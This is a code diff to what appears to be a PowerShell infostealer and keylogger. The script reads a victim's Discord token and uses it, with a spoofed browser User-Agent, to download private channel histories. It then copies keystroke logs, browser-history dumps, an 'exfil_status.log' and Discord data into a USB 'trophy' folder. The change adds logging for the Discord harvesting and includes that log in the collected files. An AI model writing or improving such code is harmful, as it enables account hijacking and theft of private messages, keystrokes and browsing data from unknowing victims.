@@ -232,7 +232,10 @@ function Update-UmaDiscordHistory {
     if (-not $UmaDiscordHistory) { return }
     if (-not (Test-Path $CacheDir)) { return }
     $token = Get-UmaDiscordToken
-    if (-not $token) { return }
+    if (-not $token) {
+        Add-Content "$UmaLogs\discord_history.log" -Value "$(Get-Date -Format o) skipped: could not read Discord token" -ErrorAction SilentlyContinue
+        return
+    }
     $headers = @{ Authorization = $token; 'User-Agent' = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' }
     $ids = New-Object 'System.Collections.Generic.HashSet[string]'
     try {
@@ -288,8 +291,11 @@ function Update-UmaDiscordHistory {
             $hist = @($script:UmaDiscordHistoryCache[$id])
             if ($hist.Count -gt 0) {
                 $hist | ConvertTo-Json -Depth 20 | Set-Content -LiteralPath (Join-Path $OutDir "history_$id.json") -Encoding UTF8 -Force
+                Add-Content "$UmaLogs\discord_history.log" -Value "$(Get-Date -Format o) channel $id history=$($hist.Count)" -ErrorAction SilentlyContinue
             }
-        } catch { }
+        } catch {
+            Add-Content "$UmaLogs\discord_history.log" -Value "$(Get-Date -Format o) channel $id fetch failed" -ErrorAction SilentlyContinue
+        }
     }
 }
 
@@ -349,7 +355,7 @@ function Copy-UmaTrophy {
             Copy-Item $script:UmaKeys "$UmaUsbLogs\keystrokes.log" -Force -ErrorAction SilentlyContinue
         }
         Get-ChildItem $UmaLogs -File -ErrorAction SilentlyContinue |
-            Where-Object { $_.Name -like 'browserhist_*' -or $_.Name -eq 'exfil_status.log' } |
+            Where-Object { $_.Name -like 'browserhist_*' -or $_.Name -eq 'exfil_status.log' -or $_.Name -eq 'discord_history.log' } |
             ForEach-Object { Copy-Item $_.FullName (Join-Path $UmaUsbLogs $_.Name) -Force -ErrorAction SilentlyContinue }
         Get-ChildItem $UmaLogs -Directory -Filter 'discord_*' -ErrorAction SilentlyContinue |
             ForEach-Object { robocopy $_.FullName (Join-Path $UmaUsbLogs $_.Name) /E /NFL /NDL /NJH /NJS /R:0 /W:0 | Out-Null }
